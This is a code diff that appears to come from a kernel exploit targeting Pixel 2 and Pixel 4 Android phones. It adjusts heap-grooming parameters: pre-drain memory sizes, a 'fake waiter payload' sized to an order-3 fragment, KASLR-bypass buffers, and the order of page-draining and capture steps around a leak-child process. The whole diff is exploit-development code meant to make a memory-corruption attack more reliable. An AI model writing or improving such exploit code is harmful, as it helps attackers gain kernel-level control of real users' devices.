@@ -95,7 +95,7 @@ namespace {
                   "pixel4 fake waiter payload must fit in one order-3 frag");
     constexpr size_t kPixel2PredrainMaxBytes = 1792ULL << 20;
     constexpr size_t kPixel2PredrainMinBytes = 128ULL << 20;
-    constexpr size_t kPixel2PredrainReserveBytes = 256ULL << 20;
+    constexpr size_t kPixel2PredrainReserveBytes = 48ULL << 20;
     constexpr size_t kPixel2KASLRPostBytes = 128ULL << 20;
     constexpr size_t kPixel2PostCaptureBytes = 256ULL << 20;
 
@@ -833,7 +833,7 @@ namespace {
         for (size_t off = 0; off < kPixel2PredrainMaxBytes; off += 4096) {
             b[off] = 1;
             allocated += 4096;
-            if ((off & ((16ULL << 20) - 1)) == 0 &&
+            if ((off & ((4ULL << 20) - 1)) == 0 &&
                 allocated >= kPixel2PredrainMinBytes) {
                 const size_t free_bytes = read_memfree_bytes();
                 if (free_bytes != 0 &&
@@ -1336,6 +1336,7 @@ namespace {
                         sent_total, count);
             }
         };
+        if (user_page_capture) drain_unmovable_order3(512);
         const pid_t leak_child = clone_leak_child();
         if (user_page_capture) {
             drain_unmovable_order3(512);
@@ -1672,9 +1673,12 @@ namespace {
         if (user_page_capture) drain_unmovable_order3(512);
         void *predrain_map = nullptr;
         if (user_page_capture) {
-            predrain_map = predrain_movable_pages();
             if (!prepare_capture_pages(capture_bytes)) {
-                if (predrain_map) munmap(predrain_map, kPixel2PredrainMaxBytes);
+                cleanup_heap_state(true);
+                return 0;
+            }
+            predrain_map = predrain_movable_pages();
+            if (!predrain_map) {
                 cleanup_heap_state(true);
                 return 0;
             }
